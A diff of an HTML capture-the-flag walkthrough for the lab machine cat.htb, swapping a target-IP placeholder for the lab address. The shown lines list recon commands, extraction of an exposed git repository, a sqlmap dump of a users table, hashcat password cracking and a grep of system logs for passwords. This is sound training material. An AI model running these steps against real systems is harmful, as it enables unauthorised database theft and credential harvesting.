@@ -1241,7 +1241,7 @@ p a,li a,td a{overflow-wrap:anywhere;word-break:break-word}
     <pre class="sv-ascii">[cat.htb] <span class="dim">:22 ssh &middot; :80 apache 2.4.41</span>
         <span class="e">|</span>
         <span class="e">|</span>  <span class="e">nmap + feroxbuster &rarr; /uploads, /.git</span>
-        <span class="e">|</span>  <span class="cmd">$ nmap -A &lt;TARGET_IP&gt; -vvv -p- -oA scans/full_scan</span>
+        <span class="e">|</span>  <span class="cmd">$ nmap -A 10.10.11.53 -vvv -p- -oA scans/full_scan</span>
         <span class="e">|</span>  <span class="cmd">$ feroxbuster -u http://cat.htb/ -w /usr/share/seclists/Discovery/Web-Content/common.txt -t 16</span>
         <span class="e">v</span>
     {/.git} <span class="dim">exposed repo in web root</span>
@@ -1285,7 +1285,7 @@ p a,li a,td a{overflow-wrap:anywhere;word-break:break-word}
     (root) <span class="dim">root.txt</span></pre>
     <div class="sv-stack"><div class="sv-node">[cat.htb]<span class="dim">:22 ssh &middot; :80 apache 2.4.41</span></div>
     <div class="sv-edge">nmap + feroxbuster &rarr; /uploads, /.git</div>
-    <span class="sv-cmd">$ nmap -A &lt;TARGET_IP&gt; -vvv -p- -oA scans/full_scan</span>
+    <span class="sv-cmd">$ nmap -A 10.10.11.53 -vvv -p- -oA scans/full_scan</span>
     <span class="sv-cmd">$ feroxbuster -u http://cat.htb/ -w /usr/share/seclists/Discovery/Web-Content/common.txt -t 16</span>
     <div class="sv-node">{/.git}<span class="dim">exposed repo in web root</span></div>
     <div class="sv-edge">git-dumper + GitTools extractor</div>
@@ -1324,15 +1324,15 @@ p a,li a,td a{overflow-wrap:anywhere;word-break:break-word}
       <h2>1. Reconnaissance &amp; initial enumeration</h2>
       <div class="draft-content">
 <h3>Target: cat.htb</h3>
-<p>(&lt;TARGET_IP&gt;)</p>
+<p>(10.10.11.53)</p>
 <h3>Port &amp; Service Discovery</h3>
 <p>We start with initial TCP and UDP scans against the target to map open ports, running services, and banners:</p>
 <pre class="term"><code><span class="p">$</span> mkdir -p scans loot shares
-<span class="p">$</span> nmap -A &lt;TARGET_IP&gt; -vvv -oA scans/first_scan
-<span class="p">$</span> nmap -A &lt;TARGET_IP&gt; -vvv -p- -oA scans/full_scan
-<span class="p">$</span> nmap -sU -A &lt;TARGET_IP&gt; --top-port 100 -vvv -oA scans/first_scan_udp</code></pre>
+<span class="p">$</span> nmap -A 10.10.11.53 -vvv -oA scans/first_scan
+<span class="p">$</span> nmap -A 10.10.11.53 -vvv -p- -oA scans/full_scan
+<span class="p">$</span> nmap -sU -A 10.10.11.53 --top-port 100 -vvv -oA scans/first_scan_udp</code></pre>
 <p>The scan identifies 22/tcp (SSH) and 80/tcp (Apache httpd 2.4.41 on Ubuntu), with HTTP redirecting to http://cat.htb/. We add cat.htb to /etc/hosts:</p>
-<pre class="term"><code><span class="p">$</span> echo "&lt;TARGET_IP&gt; cat.htb" | sudo tee -a /etc/hosts</code></pre>
+<pre class="term"><code><span class="p">$</span> echo "10.10.11.53 cat.htb" | sudo tee -a /etc/hosts</code></pre>
 <h3>Web Application &amp; Directory Enumeration</h3>
 <p>Browsing cat.htb shows a contest site where users can register via /join.php and submit cat images (alongside existing sample images like /img/cat1.jpg, /img/cat2.png, and /img/cat3.webp). Uploaded files are not immediately visible under the expected image path/naming pattern, so we run directory fuzzing with feroxbuster:</p>
 <pre class="term"><code><span class="p">$</span> feroxbuster -H "Priority: u=0, i" \
@@ -1419,7 +1419,7 @@ p a,li a,td a{overflow-wrap:anywhere;word-break:break-word}
       <h2>6. Summary of key commands &amp; steps</h2>
       <div class="draft-content">
 <table class="sv-table"><thead><tr><th>Phase</th><th>Command / technique</th><th>Outcome</th></tr></thead><tbody>
-<tr><td>Port &amp; Web Scan</td><td><code>nmap -A &lt;TARGET_IP&gt; -vvv -p- -oA scans/full_scan</code><br><code>feroxbuster -u http://cat.htb/ -w /usr/share/seclists/Discovery/Web-Content/common.txt -t 16</code></td><td>Found /uploads and exposed /.git/</td></tr>
+<tr><td>Port &amp; Web Scan</td><td><code>nmap -A 10.10.11.53 -vvv -p- -oA scans/full_scan</code><br><code>feroxbuster -u http://cat.htb/ -w /usr/share/seclists/Discovery/Web-Content/common.txt -t 16</code></td><td>Found /uploads and exposed /.git/</td></tr>
 <tr><td>Repo Extraction</td><td><code>git-dumper http://cat.htb/.git/ loot/git-dumped/</code><br><code>/path/to/GitTools/Extractor/extractor.sh loot/git-dumped/ loot/file_dump_git</code></td><td>Recovered app source code for audit</td></tr>
 <tr><td>SQLi &amp; Cracking</td><td><code>sqlmap -r sqli-request --dbms=sqlite --batch -T users --dump</code><br><code>hashcat loot/hashes_sqli /usr/share/wordlists/rockyou.txt -m 0 --username</code></td><td>Dumped users table &amp; cracked rosa password</td></tr>
 <tr><td>Log Enumeration</td><td><code>grep "password" -ri /var/log (adm group)</code></td><td>Found cleartext password reused by axel</td></tr>
